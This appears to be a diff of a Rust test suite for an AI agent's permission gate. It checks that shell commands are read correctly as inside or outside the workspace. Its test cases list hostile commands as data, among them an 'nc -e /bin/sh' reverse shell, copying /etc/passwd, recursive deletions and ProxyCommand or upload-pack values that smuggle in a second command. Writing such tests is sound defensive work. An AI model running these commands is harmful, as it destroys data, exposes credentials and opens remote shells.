+        ("powershell", r#"sc ..\victim "-Path:README.md" -Encoding ascii"#),
+        ("powershell", r#"ac ..\victim "-LiteralPath:README.md""#),
+        ("powershell", r#"Set-Content ..\victim "-Path:README.md""#),
+        ("powershell", r#"Add-Content ..\victim "-Path:README.md""#),
+        ("powershell", r#"& sc ..\victim "-Path:README.md""#),
+        // rev2 run 23 (N2): a program a carrier runs (env, command, time) given quoted in
+        // PowerShell is passed to it as plain text (`env "rm"` deleted ..\victim in 5.1)
+        ("powershell", r#"env "rm" "..\victim""#),
+        ("powershell", r#"env "del" "..\victim""#),
+        ("powershell", r#"env "cp" "README.md" "..\victim""#),
+        ("powershell", r#"env A=1 "cp" "README.md" "..\victim""#),
+        ("powershell", r#"env "touch" "..\victim""#),
+        ("powershell", r#"env 'rm' -rf "..\victim""#),
+        ("powershell", r#"env "curl" "https://x""#),
+        ("powershell", r#"env "xargs" "rm""#),
+        ("powershell", r#"env "..\m.exe""#),
+        ("powershell", r#"env env "rm" "..\victim""#),
+        ("powershell", r#"command "rm" "..\victim""#),
+        ("powershell", r#"command -p "cp" "README.md" "..\victim""#),
+        ("powershell", r#"command "Remove-Item" "..\victim""#),
+        ("powershell", r#""env" "rm" "..\victim""#),
+        ("powershell", r#"'command' "rm" "..\victim""#),
+        ("powershell", r#"time "rm" "..\victim""#),
+        ("powershell", r#"time env "rm" "..\victim""#),
+        ("powershell", r#""env" A=1 env "rm" "..\victim""#),
+    ]
+    .into_iter()
+    .map(|(shell, command)| (shell, command.replace("{other}", &other_text)))
+    .collect();
+    #[cfg(unix)]
+    {
+        std::os::unix::fs::symlink(&other, workspace.join("link")).unwrap();
+        outside.push(("bash", "touch link/x".into()));
+        outside.push(("bash", "echo x > link/../x".into()));
+    }
+    // a UNC path, as Git Bash reads an unquoted Windows path (on Linux it names a file here)
+    #[cfg(windows)]
+    outside.push(("bash", "node \\\\server\\share\\x.js".into()));
+    // an installed tool by its quoted drive path (rev2 run 19: native read it `run`)
+    #[cfg(windows)]
+    outside.push((
+        "powershell",
+        "node \"C:\\Program Files\\nodejs\\node_modules\\npm\\bin\\npm-cli.js\" install -g foo"
+            .into(),
+    ));
+    let inside: Vec<(&str, String)> = [
+        ("bash", "echo x > notes.txt"),
+        ("bash", "echo hello ../world > notes.txt"),
+        ("bash", "mkdir generated"),
+        ("bash", "touch src/new.py"),
+        ("bash", "cp README.md src/copy.md"),
+        ("bash", "cd src && touch x.py"),
+        ("bash", "cd src; touch x.py"),
+        ("bash", "sed -i 's/x/y/' README.md"),
+        ("bash", "sed -n '1,5p;/x/d' README.md"),
+        ("bash", "awk '$1 > 5 {print $2}' README.md"),
+        ("bash", "git worktree add wt"),
+        ("bash", "cat README.md | tee out.txt"),
+        ("bash", "cargo test > test.log 2>&1"),
+        ("bash", "sort -o sorted.txt README.md"),
+        ("bash", "env FOO=1 cargo test"),
+        ("bash", "RUST_LOG=debug cargo test"),
+        ("bash", "echo x > \"{ws}/notes.txt\""),
+        ("bash", "git status"),
+        ("powershell", "Set-Content -Path notes.txt -Value x"),
+        (
+            "powershell",
+            "Set-Content -Path \"{ws}\\notes.txt\" -Value ../x",
+        ),
+        ("powershell", "Copy-Item README.md src/c.md"),
+        ("powershell", "echo x > notes.txt"),
+        ("bash", "rg foo src"),
+        ("bash", "fd -e py"),
+        ("bash", "less README.md"),
+        ("bash", "git grep foo"),
+        ("bash", "git rebase main"),
+        ("bash", "git mv README.md src/README.md"),
+        ("bash", "touch src/*.py"),
+        ("bash", "command -v git"),
+        ("bash", "printf '%s' x > notes.txt"),
+        ("bash", "sort README.md"),
+        ("bash", "tree -L 2 src"),
+        (
+            "powershell",
+            "New-Item -ItemType File -Path n.txt -Value '../x'",
+        ),
+        (
+            "powershell",
+            "Set-Content -Path notes.txt -Value x -Encoding utf8",
+        ),
+        // still routine once rev2's run 12 is closed
+        // (Python also reads `awk '$2 > $3'`, `${x#a}`, `Push-Location src` and `% { $_.Name }` as
+        // inside; the native reader asks for them, as it did before: fail-closed, not parity)
+        ("bash", "awk '{ if ($3 > 100) print $1 }' README.md"),
+        ("bash", "awk 'NR > 1 {print $1}' README.md"),
+        ("bash", "sed -i.bak 's/a/b/' README.md"),
+        ("bash", "sed --in-place=.orig 's/a/b/' README.md"),
+        ("bash", "python -m json.tool README.md"),
+        ("bash", "python -m json.tool README.md out.json"),
+        ("bash", "sort --output=sorted.txt README.md"),
+        ("bash", "cd -P src && touch x.py"),
+        ("bash", "cd -- src && touch x.py"),
+        ("bash", "/usr/bin/cat README.md"),
+        (
+            "powershell",
+            "Get-Content README.md | Set-Content notes.txt",
+        ),
+        ("powershell", "Get-Content README.md 2>&1 > notes.txt"),
+        // rev2 run 15: still routine
+        ("bash", "cat README.md 2>>notes.txt"),
+        ("powershell", "Get-Content README.md 2>>notes.txt"),
+        ("bash", "python3 -X dev -m json.tool README.md out.json"),
+        ("bash", "python -m mypkg.cli"),
+        ("bash", "python -m py_compile src/x.py"),
+        ("bash", "python -m compileall -q src"),
+        ("bash", "git reflog"),
+        ("bash", "git reflog show main"),
+        ("bash", "git branch -v"),
+        ("bash", "git branch --list 'x*'"),
+        ("bash", "git branch --contains HEAD"),
+        ("bash", "git tag -l 'v*'"),
+        ("bash", "python -X dev script.py"),
+        ("bash", "python -X utf8 -m json.tool README.md out.json"),
+        ("bash", "node --max-old-space-size=4096 x.js"),
+        // rev2 run 17: still routine
+        ("bash", "node x.js"),
+        ("bash", "node -r ./m.js x.js"),
+        ("bash", "node --enable-source-maps --no-warnings x.js"),
+        ("bash", "node --test"),
+        ("bash", "node --test --test-name-pattern foo test/"),
+        ("bash", "node --version"),
+        ("bash", "deno run -A x.ts"),
+        ("bash", "deno run --allow-read=. x.ts"),
+        ("bash", "deno x.ts"),
+        ("bash", "deno test -A"),
+        ("bash", "bun run x.ts"),
+        ("bash", "bun x.ts"),
+        ("bash", "bun test"),
+        ("bash", "python -m mypkg"),
+        // rev2 run 19: still routine (the code named is the workspace's own)
+        ("bash", "node ./x.js"),
+        ("bash", "node src/x.js"),
+        ("bash", "node \"{ws}/x.js\""),
+        ("bash", "node --import ./m.mjs x.js"),
+        ("bash", "node --require=./m.js x.js"),
+        ("bash", "node --test test/ a.test.js"),
+        ("bash", "node --test --test-reporter spec"),
+        ("bash", "node --test --test-reporter=./r.mjs"),
+        ("bash", "deno run ./x.ts"),
+        ("bash", "deno test x_test.ts"),
+        ("bash", "bun test src"),
+        ("bash", "bun run -r ./m.ts x.ts"),
+        ("bash", "bun --preload ./m.ts x.ts"),
+        ("bash", "bun run build"),
+        ("bash", "python script.py"),
+        ("bash", "python src/x.py"),
+        ("bash", "python \"{ws}/script.py\""),
+        ("bash", "python -W ignore script.py"),
+        ("bash", "python -W ignore::DeprecationWarning script.py"),
+        ("powershell", "node .\\x.js"),
+        ("powershell", "python src\\x.py"),
+    ]
+    .into_iter()
+    .map(|(shell, command)| (shell, command.replace("{ws}", &ws_native)))
+    .collect();
+    let all: Vec<&str> = vec![
+        "read",
+        "edit",
+        "test",
+        "build",
+        "run",
+        "git",
+        "delete",
+        "git-remote",
+        "network",
+        "install",
+    ];
+    // The optional categories, consented: a network or remote command's own write is still
+    // bounded by the workspaces.
+    let optional_outside: Vec<(&str, String)> = [
+        ("bash", "curl -o ../page.html https://example.com"),
+        ("bash", "curl --output=../page.html https://example.com"),
+        ("bash", "wget -O ../page.html https://example.com"),
+        ("bash", "wget -P {other} https://example.com"),
+        ("bash", "git clone https://example.com/r.git {other}/clone"),
+        ("bash", "rm -rf ../gone"),
+        ("bash", "scp host:/etc/passwd ../passwd"),
+        (
+            "powershell",
+            "Invoke-WebRequest https://example.com -OutFile ../page.html",
+        ),
+        ("powershell", "Remove-Item -Recurse ../gone"),
+        ("bash", "git archive -o ../x.zip HEAD"),
+        ("bash", "git fetch --upload-pack='touch ../x' origin"),
+        ("bash", "git push --receive-pack='touch ../x' origin"),
+        ("bash", "git submodule foreach 'touch ../x'"),
+        ("bash", "ssh -o ProxyCommand='touch ../x' host"),
+        ("bash", "ssh -F ./cfg host"),
+        ("bash", "rsync -e 'touch ../x' a host:b"),
+        ("bash", "scp -S ./evil a host:b"),
+        ("bash", "curl -w '%output{../x}' https://example.com"),
+        ("bash", "wget --config=./rc https://example.com"),
+        ("bash", "gh config set editor vim"),
+        ("bash", "gh auth setup-git"),
+        ("bash", "gh alias set x '!touch ../x' --shell"),
+        ("bash", "nc -e /bin/sh host 1"),
+        ("bash", "ncat --sh-exec 'touch ../x' host 1"),
+        // long options by any prefix (rev2 G3)
+        ("bash", "git archive --out=../x.zip HEAD"),
+        ("bash", "git fetch --upload='touch ../x' origin"),
+        ("bash", "wget --conf=./rc https://example.com"),
+        ("bash", "wget --output-d=../x https://example.com"),
+    ]
+    .into_iter()
+    .map(|(shell, command)| (shell, command.replace("{other}", &other_text)))
+    .collect();
+
+    let mut failures = Vec::new();
+    let default_consent = Consent::ask();
+    let mut all_consent = Consent::ask();
+    all_consent.categories = all.iter().map(|category| category.to_string()).collect();
+    for (cases, categories, consent, expect_within) in [
+        (
+            &outside,
+            &default_consent.categories,
+            &default_consent,
+            false,
+        ),
+        (
+            &optional_outside,
+            &all_consent.categories,
+            &all_consent,
+            false,
+        ),
+        (&inside, &default_consent.categories, &default_consent, true),
+    ] {
+        let categories = categories.iter().map(String::as_str).collect::<Vec<_>>();
+        let oracle = python_operations(&workspace, &brain, &categories, cases);
+        for ((shell, command), python) in cases.iter().zip(oracle) {
+            let native = native_operation(&workspace, &brain, consent, shell, command);
+            let python_within = python["within"].as_bool().unwrap();
+            if python_within != expect_within || native.within != expect_within {
+                failures.push(format!(
+                    "{shell}: {command}\n    expected within={expect_within}; python within={python_within} {} {}; rust within={} {} {:?} {:?}",
+                    python["category"], python["outside"], native.within, native.category,
+                    native.outside, native.resources
+                ));
+            }
+            // A read is granted in every mode, whatever `within` says: nothing that writes or
+            // runs outside may be read as one, in either reader.
+            if !expect_within && (native.category == "read" || python["category"] == "read") {
+                failures.push(format!(
+                    "{shell}: {command}\n    read as a read (granted in every mode): python {} rust {}",
+                    python["category"], native.category
+                ));
+            }
+            if expect_within && python["category"].as_str() != Some(native.category.as_str()) {
+                failures.push(format!(
+                    "{shell}: {command}\n    category: python {} rust {}",
+                    python["category"], native.category
+                ));
+            }
+        }
+    }
+    // A read is granted in every mode: what changes the work tree is not one, in either reader.
+    let not_read: Vec<(&str, String)> = [
+        // N1 `git stash` alone is `git stash push`: it changes the work tree
+        ("bash", "git stash"),
+        ("bash", "git stash -u"),
+        // a reader named by a path runs whatever that file holds
+        ("bash", "./cat README.md"),
+        ("bash", "tools/grep foo README.md"),
+        ("powershell", ".\\Get-Content README.md"),
+        ("powershell", "x\\Get-Content README.md"),
+        // N1 class: a reflog expiry or deletion, a branch made beside a listing option
+        ("bash", "git reflog expire --expire=now --all"),
+        ("bash", "git reflog delete HEAD@{0}"),
+        ("bash", "git reflog drop"),
+        ("bash", "git branch -v x"),
+        ("bash", "git branch -vv x"),
+        ("bash", "git branch -a x"),
+        ("bash", "git branch -v -m a b"),
+        ("bash", "git tag -l -a x"),
+        // `-v` is verbose, not `-V`: the script runs
+        ("bash", "python -v script.py"),
+    ]
+    .into_iter()
+    .map(|(shell, command)| (shell, command.to_owned()))
+    .collect();
+    let categories = default_consent
+        .categories
+        .iter()
+        .map(String::as_str)
+        .collect::<Vec<_>>();
+    let oracle = python_operations(&workspace, &brain, &categories, &not_read);
+    for ((shell, command), python) in not_read.iter().zip(oracle) {
+        let native = native_operation(&workspace, &brain, &default_consent, shell, command);
+        if native.category == "read" || python["category"] == "read" {
+            failures.push(format!(
+                "{shell}: {command}\n    read as a read (granted in every mode): python {} rust {}",
+                python["category"], native.category
+            ));
+        }
+    }
+    let _ = std::fs::remove_dir_all(&base);
+    assert!(
+        failures.is_empty(),
+        "{} permission reading failures:\n{}",
+        failures.len(),
+        failures.join("\n")
+    );
+}
+
 fn establish_owner(root: &Path) -> String {
     let made = Command::new(
         std::env::var_os("MENTIS_PARITY_PYTHON")
@@ -1172,7 +2150,10 @@ fn owner_routine_task_choice_is_committed_before_the_runtime_answer() {
 /// work: `mode` set on the request (`consent-set`, as `consent.set_task` records it), then the
 /// stamp the posting doors move after such a commit. Returns what the run was answered with, the
 /// question's closing (`lapsed.reason`, nobody's answer) and the audited authority.
-fn asked_then_mode_changed(mode: &str, then_answer: bool) -> (Value, Option<String>, Option<String>) {
+fn asked_then_mode_changed(
+    mode: &str,
+    then_answer: bool,
+) -> (Value, Option<String>, Option<String>) {
     let root = brain();
     let workspace = root.with_file_name(format!("native-permission-mode-{mode}-{then_answer}"));
     std::fs::create_dir_all(&workspace).unwrap();
@@ -1260,10 +2241,7 @@ fn asked_then_mode_changed(mode: &str, then_answer: bool) -> (Value, Option<Stri
                 conversation: Some(run.conversation.clone()),
                 turn: Some("ent-owner-answer-turn".into()),
                 caused_by: Some(asked.clone()),
-                detail: Some(mentis_record::pyjson::dict([(
-                    "label",
-                    Py::str("Deny"),
-                )])),
+                detail: Some(mentis_record::pyjson::dict([("label", Py::str("Deny"))])),
                 ..ActRecord::default()
             })
             .unwrap();
@@ -1327,7 +2305,10 @@ fn a_mode_that_still_asks_leaves_the_question_to_the_owner() {
 
 #[test]
 fn a_question_whose_run_ended_stops_being_asked() {
-    for (act, reason) in [("result-returned", "run-ended"), ("execution-stop-asked", "run-stopped")] {
+    for (act, reason) in [
+        ("result-returned", "run-ended"),
+        ("execution-stop-asked", "run-stopped"),
+    ] {
         let root = brain();
         let workspace = root.with_file_name(format!("native-permission-over-{act}"));
         std::fs::create_dir_all(&workspace).unwrap();
@@ -1387,7 +2368,10 @@ fn a_question_whose_run_ended_stops_being_asked() {
             .unwrap();
         let began = std::time::Instant::now();
         let answer = asking.join().unwrap();
-        assert!(began.elapsed() < Duration::from_secs(30), "not after the whole wait");
+        assert!(
+            began.elapsed() < Duration::from_secs(30),
+            "not after the whole wait"
+        );
         assert_eq!(answer.result["outcome"]["optionId"], "reject-it", "{act}");
         let lapsed = writer
             .run(|tx| {
